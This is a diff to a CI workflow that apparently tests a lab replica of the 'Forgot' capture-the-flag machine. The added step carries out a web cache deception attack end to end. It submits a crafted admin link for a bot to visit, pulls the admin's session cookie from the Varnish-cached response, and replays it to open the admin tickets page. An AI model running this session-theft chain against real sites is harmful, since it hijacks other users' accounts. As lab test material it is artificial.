@@ -70,6 +70,33 @@ jobs:
             -L http://127.0.0.1:18080/escalate -o /tmp/forgot-escalate-submit.html
           grep -q 'queued for administrator review' /tmp/forgot-escalate-submit.html
           docker exec forgot-ci mysql --protocol=socket -N -e "SELECT COUNT(*) FROM app.escalate WHERE user='robert-dev-10090' AND issue='Support portal question'" | grep -qx "1"
+      - name: Verify administrator wildcard route and Varnish cache leak
+        run: |
+          set -euo pipefail
+          cache_url='http://forgot.htb/admin_tickets/static/ci-cache-proof'
+          curl -fsS -b /tmp/forgot-cookies.txt -H 'Host: forgot.htb' \
+            --data-urlencode 'issue=Support portal question' \
+            --data-urlencode "link=${cache_url}" \
+            --data-urlencode 'reason=Please review this support request.' \
+            -L http://127.0.0.1:18080/escalate -o /tmp/forgot-cache-submit.html
+          grep -q 'queued for administrator review' /tmp/forgot-cache-submit.html
+          for attempt in $(seq 1 45); do
+            visited="$(docker exec forgot-ci mysql --protocol=socket -N -e "SELECT visited FROM app.escalate WHERE link='http://forgot.htb/admin_tickets/static/ci-cache-proof' ORDER BY id DESC LIMIT 1")"
+            if [ "$visited" = "1" ]; then break; fi
+            sleep 1
+          done
+          test "$visited" = "1"
+          curl -fsS -D /tmp/forgot-cache-headers -o /tmp/forgot-cache-body \
+            -H 'Host: forgot.htb' http://127.0.0.1:18080/admin_tickets/static/ci-cache-proof
+          grep -q 'Logged In As admin' /tmp/forgot-cache-body
+          grep -q 'Infrastructure access review' /tmp/forgot-cache-body
+          grep -qi '^Via:.*varnish' /tmp/forgot-cache-headers
+          grep -qi '^X-Varnish:' /tmp/forgot-cache-headers
+          admin_cookie="$(sed -n 's/^[Ss]et-[Cc]ookie: session=\\([^;]*\\).*/\\1/p' /tmp/forgot-cache-headers | tr -d '\\r' | tail -n 1)"
+          test -n "$admin_cookie"
+          curl -fsS -H 'Host: forgot.htb' -H "Cookie: session=$admin_cookie" \
+            http://127.0.0.1:18080/admin_tickets -o /tmp/forgot-admin-tickets.html
+          grep -q 'Infrastructure access review' /tmp/forgot-admin-tickets.html
       - name: Verify Host-header reset visitor and token callback
         run: |
           set -euo pipefail
